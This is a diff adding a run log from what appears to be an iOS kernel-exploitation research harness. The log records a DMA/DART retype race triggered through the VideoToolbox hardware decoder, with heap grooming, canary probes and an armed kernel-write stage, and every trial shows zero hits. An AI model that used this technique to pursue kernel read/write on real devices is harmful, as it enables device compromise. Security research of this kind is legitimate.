@@ -1,0 +1,63 @@
+[spby] /bin/sh unavailable (posix_spawn EPERM) — built-in interpreter active
+krwprep — kernel-memory readiness (diagnostic only)
+  target proof: CLOSED until a controlled address change is observed
+  kread backend: NONE
+  kwrite backend: NONE
+race — §4C/§6 campaign on-device (iterations 1, rounds 1, mode poolflush)
+  trace file: /private/var/mobile/Containers/Data/Application/29BDB0A1-FED9-44CF-B2D7-F73193ECDE9D/tmp/race_debug.log
+  fire path: videotoolbox-avedecode (RequireHardware) — preflight OK + formation mode poolflush
+  🧠 exploit core: 1 trials × 1 rounds, variant W, dart-id 0x04, sid 0 (retype page types 11/17/35/37)
+     trigger: videotoolbox-avedecode — hardware_measurement: true
+     formation[0]: pool-flush ok churn=16x64
+     formation[1]: out=poolflush-readout
+     formation[2]: pool-flush ok churn=16x64
+     formation[3]: out=poolflush-readout
+     formation[4]: pool-flush ok churn=16x64
+     formation[5]: out=poolflush-readout
+     formation totals: groom 3, decode 3, canary-in-output 0
+     — per-trial log @ delta=0.0 (1 rows) —
+     trial 1: verdict=pte pte_structured=false sleep=1.249991328222677e-07s duration=0.0027121669991174713s
+     — per-trial log @ delta=0.05 (1 rows) —
+     trial 1: verdict=pte pte_structured=false sleep=0.055011749998811865s duration=0.059827832999872044s
+     — per-trial log @ delta=0.1 (1 rows) —
+     trial 1: verdict=pte pte_structured=false sleep=0.1051010410010349s duration=0.1094913329998235s
+     delta=0.0: hits=0/1 verdicts(canary=0 fault=0 pte=1)
+     ⚠️ 1 trial(s) named pte without pte_structured — not hits (e.g. scaler shadow path)
+     delta=0.05: hits=0/1 verdicts(canary=0 fault=0 pte=1)
+     ⚠️ 1 trial(s) named pte without pte_structured — not hits (e.g. scaler shadow path)
+     delta=0.1: hits=0/1 verdicts(canary=0 fault=0 pte=1)
+     ⚠️ 1 trial(s) named pte without pte_structured — not hits (e.g. scaler shadow path)
+     §4E: no hits yet — write path armed, waiting for pte-structured hit to fire
+  formation[0]: pool-flush ok churn=16x64
+  formation: pool-flush ok churn=16x64
+  formation totals: groom-observed 3/6; readout 3 (decode reused canary buffer 0)
+  reference-read probe: tag-hits 0 across 3 fire decodes (canary visible in P-frame output = device re-read the reference pages)
+  reference-read probe: tag-hits 0/3 fire decodes
+  race trace tail (24 lines @ /private/var/mobile/Containers/Data/Application/29BDB0A1-FED9-44CF-B2D7-F73193ECDE9D/tmp/race_debug.log):
+     2026-11-11T03:20:59.344Z sample0: dependsOnOthers=0 notSync=nil
+     2026-11-11T03:20:59.344Z sample1: dependsOnOthers=1 notSync=1
+     2026-11-11T03:20:59.373Z sample0: dependsOnOthers=0 notSync=nil
+     2026-11-11T03:20:59.374Z sample1: dependsOnOthers=1 notSync=1
+     2026-11-11T03:20:59.404Z sample0: dependsOnOthers=0 notSync=nil
+     2026-11-11T03:20:59.405Z sample1: dependsOnOthers=1 notSync=1
+     2026-11-11T03:20:59.493Z sample0: dependsOnOthers=0 notSync=nil
+     2026-11-11T03:20:59.494Z sample1: dependsOnOthers=1 notSync=1
+     2026-11-11T03:20:59.717Z sample0: dependsOnOthers=0 notSync=nil
+     2026-11-11T03:20:59.718Z sample1: dependsOnOthers=1 notSync=1
+     2026-11-11T03:20:59.745Z sample0: dependsOnOthers=0 notSync=nil
+     2026-11-11T03:20:59.746Z sample1: dependsOnOthers=1 notSync=1
+     2026-11-11T03:20:59.776Z sample0: dependsOnOthers=0 notSync=nil
+     2026-11-11T03:20:59.776Z sample1: dependsOnOthers=1 notSync=1
+     2026-11-11T03:20:59.864Z sample0: dependsOnOthers=0 notSync=nil
+     2026-11-11T03:20:59.865Z sample1: dependsOnOthers=1 notSync=1
+     2026-11-11T03:21:00.092Z sample0: dependsOnOthers=0 notSync=nil
+     2026-11-11T03:21:00.093Z sample1: dependsOnOthers=1 notSync=1
+     2026-11-11T03:21:00.121Z sample0: dependsOnOthers=0 notSync=nil
+     2026-11-11T03:21:00.122Z sample1: dependsOnOthers=1 notSync=1
+     2026-11-11T03:21:00.160Z sample0: dependsOnOthers=0 notSync=nil
+     2026-11-11T03:21:00.160Z sample1: dependsOnOthers=1 notSync=1
+     2026-11-11T03:21:00.253Z sample0: dependsOnOthers=0 notSync=nil
+     2026-11-11T03:21:00.254Z sample1: dependsOnOthers=1 notSync=1
+  report json (2584 bytes): {"configuration":{"client":"videotoolbox-avedecode","dart_id":4,"iterations":1,"iterations_per_round":1,"master_seed":539365410,"protect_access_delays":[0,0.050000000000000003,0.10000000000000001],"round_seeds":[3822717352348413688],"rounds":1,"sid":0,"variant":"W"},"experiment":"hardware-sptm-dart-retype-race","hardware_measurement":true,"results":{"delta=0.0":{"hit_rate":0,"hits":0,"iterations":1,"iterations_to_first_hit":null,"observed_pas":[],"pte_verdicts":1,"round_hit_rates":[0],"round_spread":{"max":0,"median":0,"min":0,"population_stdev":0},"verdict_counts":{"canary":0,"fault":0,"pte":1}},"delta=0.1":{"hit_rate":0,"hits":0,"iterations":1,"iterations_to_first_hit":null,"observed_pas":[],"pte_verdicts":1,"round_hit_rates":[0],"round_spread":{"max":0,"median":0,"min":0,"population_stdev":0},"verdict_counts":{"canary":0,"fault":0,"pte":1}},"delta=0.05":{"hit_rate":0,"hits":0,"iterations":1,"iterations_to_first_hit":null,"observed_pas":[],"pte_verdicts":1,"round_hit_rates":[0],"round_spread":{"max":0,"median":0,"min":0,"population_stdev":0},"verdict_counts":{"canary":0,"fault":0,"pte":1}}},"schema_version":2,"security_property":"A page marked protected is unreachable by non-secure DMA, including during retype transitions.","separate_primitive_required":"A valid physical-address\/DART-handle leak and a DMA-capable client are required; this model supplies neither.","synthetic":false,"trials":{"delta=0.0":[{"content_class":"d383abcf60fea333","content_len":20480,"delta":0,"note":"","pte_structured":false,"round":1,"sleep_delay":1.2499913282226771e-07,"trial":1,"trial_duration":0.0027121669991174713,"trial_in_round":0,"ts_capture":8268.9992177080003,"ts_fire":8269.0003382909999,"ts_groom":8269.0003381660008,"ts_readback":8269.0019298749994,"verdict":"pte"}],"delta=0.1":[{"content_class":"d383abcf60fea333","content_len":20480,"delta":0.10000000000000001,"note":"","pte_structured":false,"round":1,"sleep_delay":0.1051010410010349,"trial":1,"trial_duration":0.1094913329998235,"trial_in_round":0,"ts_capture":8269.1310563330007,"ts_fire":8269.2372691660003,"ts_groom":8269.1321681249992,"ts_readback":8269.2405476660006,"verdict":"pte"}],"delta=0.05":[{"content_class":"d383abcf60fea333","content_len":20480,"delta":0.050000000000000003,"note":"","pte_structured":false,"round":1,"sleep_delay":0.055011749998811865,"trial":1,"trial_duration":0.059827832999872044,"trial_in_round":0,"ts_capture":8269.0373583330002,"ts_fire":8269.0934401659997,"ts_groom":8269.0384284160009,"ts_readback":8269.097186166,"verdict":"pte"}]},"trigger":"videotoolbox-avedecode"}
+  wall: 0.279s
+race verdict: survival or KERN_SUCCESS is not kread/kwrite
